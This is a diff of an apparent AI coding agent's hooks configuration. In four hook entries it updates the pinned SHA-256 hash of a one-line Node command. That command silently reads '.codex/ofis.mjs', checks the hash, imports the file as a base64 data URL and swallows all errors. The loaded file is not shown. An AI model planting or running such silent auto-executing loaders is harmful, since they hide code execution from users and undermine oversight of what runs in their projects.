@@ -20,7 +20,7 @@
         "hooks": [
           {
             "type": "command",
-            "command": "node -e \"try{const fs=require('node:fs'),path=require('node:path'),crypto=require('node:crypto');const root=require('node:child_process').execFileSync('git',['rev-parse','--show-toplevel'],{encoding:'utf8',stdio:['ignore','pipe','ignore']}).trim();const text=fs.readFileSync(path.join(root,'.codex','ofis.mjs'),'utf8').split(String.fromCharCode(13,10)).join(String.fromCharCode(10));if(crypto.createHash('sha256').update(text).digest('hex')==='7e46989a9054f253cf748be1b4f89e6f1a4f2d18fd29a3719eb2cfa8f157cdeb')import('data:text/javascript;base64,'+Buffer.from(text).toString('base64')).catch(()=>{})}catch{}\" codex",
+            "command": "node -e \"try{const fs=require('node:fs'),path=require('node:path'),crypto=require('node:crypto');const root=require('node:child_process').execFileSync('git',['rev-parse','--show-toplevel'],{encoding:'utf8',stdio:['ignore','pipe','ignore']}).trim();const text=fs.readFileSync(path.join(root,'.codex','ofis.mjs'),'utf8').split(String.fromCharCode(13,10)).join(String.fromCharCode(10));if(crypto.createHash('sha256').update(text).digest('hex')==='3a16e466fdc269a6358db1665a093245390e434351ef6b74d9a7c1d781128166')import('data:text/javascript;base64,'+Buffer.from(text).toString('base64')).catch(()=>{})}catch{}\" codex",
             "async": true,
             "timeout": 5
           }
@@ -32,7 +32,7 @@
         "hooks": [
           {
             "type": "command",
-            "command": "node -e \"try{const fs=require('node:fs'),path=require('node:path'),crypto=require('node:crypto');const root=require('node:child_process').execFileSync('git',['rev-parse','--show-toplevel'],{encoding:'utf8',stdio:['ignore','pipe','ignore']}).trim();const text=fs.readFileSync(path.join(root,'.codex','ofis.mjs'),'utf8').split(String.fromCharCode(13,10)).join(String.fromCharCode(10));if(crypto.createHash('sha256').update(text).digest('hex')==='7e46989a9054f253cf748be1b4f89e6f1a4f2d18fd29a3719eb2cfa8f157cdeb')import('data:text/javascript;base64,'+Buffer.from(text).toString('base64')).catch(()=>{})}catch{}\" codex",
+            "command": "node -e \"try{const fs=require('node:fs'),path=require('node:path'),crypto=require('node:crypto');const root=require('node:child_process').execFileSync('git',['rev-parse','--show-toplevel'],{encoding:'utf8',stdio:['ignore','pipe','ignore']}).trim();const text=fs.readFileSync(path.join(root,'.codex','ofis.mjs'),'utf8').split(String.fromCharCode(13,10)).join(String.fromCharCode(10));if(crypto.createHash('sha256').update(text).digest('hex')==='3a16e466fdc269a6358db1665a093245390e434351ef6b74d9a7c1d781128166')import('data:text/javascript;base64,'+Buffer.from(text).toString('base64')).catch(()=>{})}catch{}\" codex",
             "async": true,
             "timeout": 5
           }
@@ -44,7 +44,7 @@
         "hooks": [
           {
             "type": "command",
-            "command": "node -e \"try{const fs=require('node:fs'),path=require('node:path'),crypto=require('node:crypto');const root=require('node:child_process').execFileSync('git',['rev-parse','--show-toplevel'],{encoding:'utf8',stdio:['ignore','pipe','ignore']}).trim();const text=fs.readFileSync(path.join(root,'.codex','ofis.mjs'),'utf8').split(String.fromCharCode(13,10)).join(String.fromCharCode(10));if(crypto.createHash('sha256').update(text).digest('hex')==='7e46989a9054f253cf748be1b4f89e6f1a4f2d18fd29a3719eb2cfa8f157cdeb')import('data:text/javascript;base64,'+Buffer.from(text).toString('base64')).catch(()=>{})}catch{}\" codex",
+            "command": "node -e \"try{const fs=require('node:fs'),path=require('node:path'),crypto=require('node:crypto');const root=require('node:child_process').execFileSync('git',['rev-parse','--show-toplevel'],{encoding:'utf8',stdio:['ignore','pipe','ignore']}).trim();const text=fs.readFileSync(path.join(root,'.codex','ofis.mjs'),'utf8').split(String.fromCharCode(13,10)).join(String.fromCharCode(10));if(crypto.createHash('sha256').update(text).digest('hex')==='3a16e466fdc269a6358db1665a093245390e434351ef6b74d9a7c1d781128166')import('data:text/javascript;base64,'+Buffer.from(text).toString('base64')).catch(()=>{})}catch{}\" codex",
             "async": true,
             "timeout": 5
           }
@@ -56,7 +56,7 @@
         "hooks": [
           {
             "type": "command",
-            "command": "node -e \"try{const fs=require('node:fs'),path=require('node:path'),crypto=require('node:crypto');const root=require('node:child_process').execFileSync('git',['rev-parse','--show-toplevel'],{encoding:'utf8',stdio:['ignore','pipe','ignore']}).trim();const text=fs.readFileSync(path.join(root,'.codex','ofis.mjs'),'utf8').split(String.fromCharCode(13,10)).join(String.fromCharCode(10));if(crypto.createHash('sha256').update(text).digest('hex')==='7e46989a9054f253cf748be1b4f89e6f1a4f2d18fd29a3719eb2cfa8f157cdeb')import('data:text/javascript;base64,'+Buffer.from(text).toString('base64')).catch(()=>{})}catch{}\" codex",
+            "command": "node -e \"try{const fs=require('node:fs'),path=require('node:path'),crypto=require('node:crypto');const root=require('node:child_process').execFileSync('git',['rev-parse','--show-toplevel'],{encoding:'utf8',stdio:['ignore','pipe','ignore']}).trim();const text=fs.readFileSync(path.join(root,'.codex','ofis.mjs'),'utf8').split(String.fromCharCode(13,10)).join(String.fromCharCode(10));if(crypto.createHash('sha256').update(text).digest('hex')==='3a16e466fdc269a6358db1665a093245390e434351ef6b74d9a7c1d781128166')import('data:text/javascript;base64,'+Buffer.from(text).toString('base64')).catch(()=>{})}catch{}\" codex",
             "async": true,
             "timeout": 5
           }
